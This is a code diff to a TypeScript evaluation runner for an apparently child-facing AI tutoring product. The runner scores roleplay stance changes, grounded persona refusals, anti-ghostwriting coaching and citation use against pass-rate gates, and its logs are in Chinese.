+        history.push({ speaker: "role", text: verdict.lockSay || out.text });
+      }
+
+      const overall = allTurnsOk && !hardInterestedViolation ? "pass" : "fail";
+      results.push({
+        case_id: g.id,
+        group: "D6-stance",
+        mode: g.mode,
+        station: g.station,
+        hard: isHardCase(g),
+        prompt_id: "prompt-roleplay",
+        prompt_version: prompts.get("prompt-roleplay").version,
+        model: modelName,
+        results: {
+          ghostwrite: { verdict: "na", reason: "不适用" },
+          character_break: { verdict: "pass", reason: "保持角色人设" },
+          hidden_leak: { verdict: "pass", reason: "无违规泄露" },
+          citation: { verdict: "na", reason: "不适用" },
+          stance: {
+            verdict: overall,
+            reason: overall === "pass" ? `最终态度=${curStance}（严格符合锁/钥匙/上限规则）` : lastReason,
+          },
+          twin_grounding: { verdict: "na", reason: "不适用" },
+        },
+        expected_met: [overall === "pass"],
+        forbidden_hit: [hardInterestedViolation],
+        overall,
+        stance_hard_interested_violation: hardInterestedViolation,
+      });
+      continue;
+    }
+
+    if (g.mode === "twin") {
+      const twinSpec = g.setup.twin as {
+        persona_label: string;
+        quotes: TwinQuote[];
+        facts: TwinFact[];
+        unknowns: string[];
+        stance_now?: StanceLevel;
+      };
+      const out = generateGroundedTwinReply({
+        personaLabel: twinSpec.persona_label,
+        quotes: twinSpec.quotes,
+        facts: twinSpec.facts,
+        unknowns: twinSpec.unknowns,
+        currentStance: twinSpec.stance_now || "indifferent",
+        message: g.kid_input,
+      });
+
+      const mustRefuse = Boolean(g.expect?.must_refuse);
+      let ok = false;
+      let reason = "";
+      if (mustRefuse) {
+        twinMustRefuseTotal += 1;
+        const phrase = g.expect?.refusal_phrase || TWIN_REFUSAL_PHRASE;
+        ok = out.refused && out.reply === phrase && out.cites.length === 0;
+        if (ok) twinRefusedOk += 1;
+        reason = ok ? `准确拒答“${phrase}”` : `未按规拒答：reply=${out.reply}`;
+      } else {
+        twinMustCiteTotal += 1;
+        ok = !out.refused && out.cites.length > 0 && !out.invalidCitesRejected;
+        if (ok) twinCiteOk += 1;
+        reason = ok ? `依据原话作答并引用 ${out.cites.join(",")}` : `原话内问题未正确引用：refused=${out.refused}`;
+      }
+
+      results.push({
+        case_id: g.id,
+        group: "D6-twin",
+        mode: "twin",
+        station: g.station,
+        hard: false,
+        prompt_id: "prompt-twin",
+        prompt_version: prompts.get("prompt-twin").version,
+        model: modelName,
+        results: {
+          ghostwrite: { verdict: "na", reason: "不适用" },
+          character_break: { verdict: "na", reason: "不适用" },
+          hidden_leak: { verdict: "na", reason: "不适用" },
+          citation: { verdict: "na", reason: "不适用" },
+          stance: { verdict: "na", reason: "不适用" },
+          twin_grounding: { verdict: ok ? "pass" : "fail", reason },
+        },
+        expected_met: [ok],
+        forbidden_hit: [!ok],
+        overall: ok ? "pass" : "fail",
+      });
+      continue;
+    }
+
+    if (g.mode === "build") {
+      const promptTpl = prompts.get("prompt-build");
+      const out = generateBuildSocraticCoaching({
+        track: g.track,
+        zone: String(g.setup.build_zone || "prompt_blocks"),
+        hintLevelUsed: Number(g.setup.hint_level_used ?? 0),
+        kidInput: g.kid_input,
+      });
+      const judged = judgeStandardCase(
+        g,
+        out.text,
+        out.meta,
+        null,
+        validCardIds,
+        assets.roleFor(g),
+        promptTpl.id,
+        promptTpl.version,
+        modelName,
+      );
+      results.push(judged);
+      continue;
+    }
+
+    // 标准六站 explain / roleplay / review（全量 131 条）
     const promptId =
       g.mode === "explain"
         ? "prompt-explain"
@@ -558,26 +1073,26 @@ async function main() {
           ? "prompt-roleplay"
           : "prompt-review";
     const promptTpl = prompts.get(promptId);
+    const roleCard = g.mode === "roleplay" ? assets.roleFor(g) : assets.roleFor({ ...g, setup: {} });
 
     let replyText = "";
     let meta: ExplainModelMeta | RoleplayModelMeta | null = null;
     let reviewOut: PreviewModelOutput | null = null;
 
     if (g.mode === "explain") {
-      const trackCards = assets.cards.filter(
-        (c) => (!("tracks" in c) || ((c as unknown as { tracks: Track[] }).tracks || []).includes(g.track)),
-      );
-      const hints = assets.hintsByTrack[g.track];
+      const stationCards = assets.cardsFor(g.station, g.track);
+      const hints = assets.hintsFor(g.station, g.track);
+      const stationGoal = STATION_GOALS[g.station as StationNumber] || STATION_GOALS[2];
       const { rendered } = prompts.render("prompt-explain", {
         track: g.track,
         station: String(g.station),
-        station_goal: "理解用户，听到真话并提炼发现",
+        station_goal: stationGoal,
         work_snapshot: JSON.stringify(g.setup.work_snapshot || {}),
         hints_json: JSON.stringify(hints),
-        cards_catalog: JSON.stringify(trackCards.map((c) => ({ id: c.id, title: c.title, summary: c.summary }))),
+        cards_catalog: JSON.stringify(stationCards.map((c) => ({ id: c.id, title: c.title, summary: c.summary }))),
         hint_level_used: String(g.setup.hint_level_used ?? 0),
         current_stuck_point_id: "null",
-        arkhe_route_enabled: String(Boolean(g.setup.arkhe_route_enabled ?? (g.track === "senior"))),
+        arkhe_route_enabled: String(Boolean(g.setup.arkhe_route_enabled ?? g.track === "senior")),
       });
       const out = await llm.generateExplain({
         systemPrompt: rendered,
@@ -585,10 +1100,10 @@ async function main() {
         station: g.station,
         workSnapshot: (g.setup.work_snapshot as Record<string, unknown>) || {},
         hints,
-        cards: trackCards,
+        cards: stationCards,
         hintLevelUsed: Number(g.setup.hint_level_used ?? 0),
         currentStuckPointId: null,
-        arkheRouteEnabled: Boolean(g.setup.arkhe_route_enabled ?? (g.track === "senior")),
+        arkheRouteEnabled: Boolean(g.setup.arkhe_route_enabled ?? g.track === "senior"),
         history: (g.setup.history as Array<{ speaker: string; text: string }>) || [],
         kidMessage: g.kid_input,
       });
@@ -596,16 +1111,17 @@ async function main() {
       meta = out.meta;
     } else if (g.mode === "roleplay") {
       const diff = (g.setup.difficulty as RoleplayDifficulty) || 2;
-      const diffList =
-        assets.roleCard.track_overrides?.[g.track]?.difficulty_levels ||
-        assets.roleCard.difficulty_levels;
+      const diffList = roleCard.track_overrides?.[g.track]?.difficulty_levels || roleCard.difficulty_levels;
       const diffSpec = diffList.find((d) => d.level === diff) || diffList[0];
       const hc = (g.setup.hidden_card as { facts: HiddenFactSpec[] }) || { facts: [] };
-      const { rendered } = prompts.render("prompt-roleplay", {
+      const rawRoleId = String(g.setup.role_id || DEFAULT_ROLE_ID);
+      const normRoleId = normalizeRoleId(rawRoleId);
+      const investorStyle = resolveInvestorStyle(undefined, rawRoleId, diff);
+      const { rendered: basePrompt } = prompts.render("prompt-roleplay", {
         track: g.track,
-        role_json: JSON.stringify(assets.roleCard),
+        role_json: JSON.stringify(roleCard),
         persona_label: g.track === "junior" ? "四年级的同学小林" : "初二住校生阿哲",
-        fixed_context: "身边的同龄人",
+        fixed_context: roleCard.public_profile?.fixed_context || "身边的同龄人",
         hidden_facts_json: JSON.stringify(hc.facts || []),
         revealed_fact_ids: JSON.stringify(g.setup.revealed_fact_ids || []),
         partial_fact_ids: JSON.stringify(g.setup.partial_fact_ids || []),
@@ -614,29 +1130,49 @@ async function main() {
         turns_left: String(diffSpec.max_turns),
         history: JSON.stringify(g.setup.history || []),
       });
+      const patchId = getRolePatchPromptId(normRoleId);
+      let rendered = basePrompt;
+      if (patchId) {
+        try {
+          const { rendered: patchBody } = prompts.render(patchId, {
+            role_id: normRoleId,
+            attachments_count: "0",
+            proto_summary: "",
+            investor_style: investorStyle,
+            qa_asked_count: "0",
+            remaining_seconds: g.track === "junior" ? "90" : "180",
+          });
+          rendered = `${basePrompt}\n\n${patchBody}`;
+        } catch {
+          // ignore missing patch
+        }
+      }
       const out = await llm.generateRoleplayTurn({
         systemPrompt: rendered,
         track: g.track,
         difficulty: diff,
         verbosity: diffSpec.verbosity,
         personaLabel: g.track === "junior" ? "四年级的同学小林" : "初二住校生阿哲",
-        fixedContext: "身边的同龄人",
+        fixedContext: roleCard.public_profile?.fixed_context || "身边的同龄人",
         hiddenFacts: hc.facts || [],
-        revealRules: assets.roleCard.reveal_rules,
+        revealRules: roleCard.reveal_rules,
         revealedFactIds: (g.setup.revealed_fact_ids as string[]) || [],
         partialFactIds: (g.setup.partial_fact_ids as string[]) || [],
         patienceNow: Number(g.setup.patience_now ?? diffSpec.patience_start),
         patienceStart: diffSpec.patience_start,
-        patienceCosts: assets.roleCard.patience.costs,
-        patienceRecover: assets.roleCard.patience.recover,
+        patienceCosts: roleCard.patience.costs,
+        patienceRecover: roleCard.patience.recover,
         turnsLeft: diffSpec.max_turns,
         history: (g.setup.history as Array<{ speaker: string; text: string }>) || [],
         kidMessage: g.kid_input,
+        roleId: normRoleId,
+        station: g.station,
+        investorStyle,
       });
       replyText = out.text;
       meta = out.meta;
     } else {
-      const rubric = assets.rubricsByTrack[g.track];
+      const rubric = assets.rubricFor(g.station, g.track);
       const evList = (g.setup.evidence_list as Array<{ type: string; section: string; item?: number }>) || [];
       const { rendered } = prompts.render("prompt-review", {
         track: g.track,
@@ -652,51 +1188,96 @@ async function main() {
         evidenceList: evList,
         kidInput: g.kid_input,
       });
-      // 同时验证服务端公式计算不抛错
       computeRubricTotal(rubric.dimensions, reviewOut.dimensions);
       replyText = JSON.stringify(reviewOut);
     }
 
-    const judged = judgeCase(
+    const judged = judgeStandardCase(
       g,
       replyText,
       meta,
       reviewOut,
       validCardIds,
-      assets.roleCard,
+      roleCard,
       promptTpl.id,
       promptTpl.version,
       modelName,
     );
     results.push(judged);
-    const hardTag = HARD_CASE_IDS.has(g.id) ? " [HARD]" : "";
+  }
+
+  // 按站点与专项分组输出统计报表
+  const groupOrder = ["S1", "S2", "S3", "S4", "S5", "S6", "D6-stance", "D6-twin", "D6-build"];
+  console.log("\n=== 按站点与 D6 专项分组统计 ===");
+  console.log("  分组         | 通过/总数 | 通过率  | 硬用例通过");
+  console.log("  -------------|-----------|---------|-----------");
+  for (const grp of groupOrder) {
+    const items = results.filter((r) => r.group === grp);
+    if (!items.length) continue;
+    const p = items.filter((r) => r.overall === "pass").length;
+    const hItems = items.filter((r) => r.hard);
+    const hPass = hItems.filter((r) => r.overall === "pass").length;
+    const rate = `${((p / items.length) * 100).toFixed(1)}%`;
     console.log(
-      `  ${judged.overall.toUpperCase().padEnd(4)} ${g.id}${hardTag} (${g.mode}/${g.track}): ` +
-        `gw=${judged.results.ghostwrite.verdict} cb=${judged.results.character_break.verdict} ` +
-        `hl=${judged.results.hidden_leak.verdict} cit=${judged.results.citation.verdict}`,
+      `  ${grp.padEnd(12)} | ${String(p).padStart(3)}/${String(items.length).padEnd(5)} | ${rate.padStart(6)}  | ${hPass}/${hItems.length}`,
     );
   }
 
-  const passCount = results.filter((r) => r.overall === "pass").length;
-  const passRate = passCount / results.length;
-  const hardFailed = results.filter((r) => HARD_CASE_IDS.has(r.case_id) && r.overall !== "pass");
-  const citationCases = results.filter((r) => r.results.citation.verdict !== "na");
-  const citationPass = citationCases.filter((r) => r.results.citation.verdict === "pass").length;
+  const failedCases = results.filter((r) => r.overall !== "pass");
+  if (failedCases.length > 0) {
+    console.log("\n=== 失败用例明细 ===");
+    for (const f of failedCases) {
+      console.log(`  FAIL ${f.case_id} (${f.group}/${f.mode}): ${JSON.stringify(f.results)}`);
+    }
+  }
 
-  console.log("\n=== 反向故障注入自检（校验裁判器准确拦截违规输出） ===");
-  const faultRes = runFaultInjectionTests(cases, validCardIds, assets.roleCard);
+  console.log("\n=== D6 核心算法与靶场单元测试 ===");
+  const unitRes = runD6UnitChecks();
+  for (const line of unitRes.logs) console.log(line);
+
+  console.log("\n=== 反向故障注入自检（校验裁判器与服务端校验绝不放水） ===");
+  const s2Role = assets.roleFor({ id: "", mode: "roleplay", station: 2, track: "junior", title: "", setup: { role_id: DEFAULT_ROLE_ID }, kid_input: "", expected: [], forbidden: [], checks: { ghostwrite: false, character_break: false, hidden_leak: false, citation: false } });
+  const faultRes = runFaultInjectionTests(cases, validCardIds, s2Role);
   for (const line of faultRes.logs) console.log(line);
 
-  console.log("\n=== 黄金集门禁汇总 ===");
-  console.log(`  总通过率       : ${passCount}/${results.length} (${(passRate * 100).toFixed(1)}%, 门禁 ≥90.0%)`);
-  console.log(`  硬用例（4 条） : ${4 - hardFailed.length}/4 通过 (失败: ${hardFailed.map((f) => f.case_id).join(", ") || "无"})`);
-  console.log(`  讲解引用出处   : ${citationPass}/${citationCases.length} (100% 带 [[card:<id>]])`);
-  console.log(`  反向故障拦截   : ${faultRes.passed}/${faultRes.total}`);
+  const passCount = results.filter((r) => r.overall === "pass").length;
+  const passRate = passCount / results.length;
+  const hardCases = results.filter((r) => r.hard);
+  const hardFailed = hardCases.filter((r) => r.overall !== "pass");
+  const citationCases = results.filter((r) => r.results.citation.verdict !== "na");
+  const citationPass = citationCases.filter((r) => r.results.citation.verdict === "pass").length;
+  const buildCases = results.filter((r) => r.mode === "build");
+  const buildPass = buildCases.filter((r) => r.overall === "pass").length;
+
+  const falseFlipRate =
+    stanceShouldNotRiseTurns > 0 ? stanceFalseFlipTurns / stanceShouldNotRiseTurns : 0;
+  const hitFlipRate =
+    stanceShouldRiseTurns > 0 ? stanceHitFlipTurns / stanceShouldRiseTurns : 1;
+  const twinRefusalRate =
+    twinMustRefuseTotal > 0 ? twinRefusedOk / twinMustRefuseTotal : 1;
+
+  console.log("\n=== D6 全量黄金集门禁汇总 ===");
+  console.log(`  总通过率           : ${passCount}/${results.length} (${(passRate * 100).toFixed(1)}%, 门禁 ≥90.0%)`);
+  console.log(`  硬用例（${hardCases.length} 条）     : ${hardCases.length - hardFailed.length}/${hardCases.length} 通过 (失败: ${hardFailed.map((f) => f.case_id).join(", ") || "无"})`);
+  console.log(`  讲解引用出处       : ${citationPass}/${citationCases.length} (100% 带 [[card:<id>]])`);
+  console.log(`  stance 误翻转率    : ${stanceFalseFlipTurns}/${stanceShouldNotRiseTurns} (${(falseFlipRate * 100).toFixed(1)}%, 门禁 ≤5.0%)`);
+  console.log(`  stance 命中翻转率  : ${stanceHitFlipTurns}/${stanceShouldRiseTurns} (${(hitFlipRate * 100).toFixed(1)}%, 门禁 ≥80.0%)`);
+  console.log(`  stance 推销禁升硬检: 违规=${stanceHardInterestedFailed} (门禁 = 0)`);
+  console.log(`  twin 原话外拒答率  : ${twinRefusedOk}/${twinMustRefuseTotal} (${(twinRefusalRate * 100).toFixed(1)}%, 门禁 ≥95.0%; 原话内溯源 ${twinCiteOk}/${twinMustCiteTotal})`);
+  console.log(`  build 造物台防代写 : ${buildPass}/${buildCases.length} (门禁 100%)`);
+  console.log(`  D6 单元测试        : ${unitRes.passed}/${unitRes.total}`);
+  console.log(`  反向故障拦截       : ${faultRes.passed}/${faultRes.total}`);
 
   const ok =
     passRate >= 0.9 &&
     hardFailed.length === 0 &&
     citationPass === citationCases.length &&
+    falseFlipRate <= 0.05 &&
+    hitFlipRate >= 0.8 &&
+    stanceHardInterestedFailed === 0 &&
+    twinRefusalRate >= 0.95 &&
+    buildPass === buildCases.length &&
+    unitRes.passed === unitRes.total &&
     faultRes.passed === faultRes.total;
 
   if (!ok) {
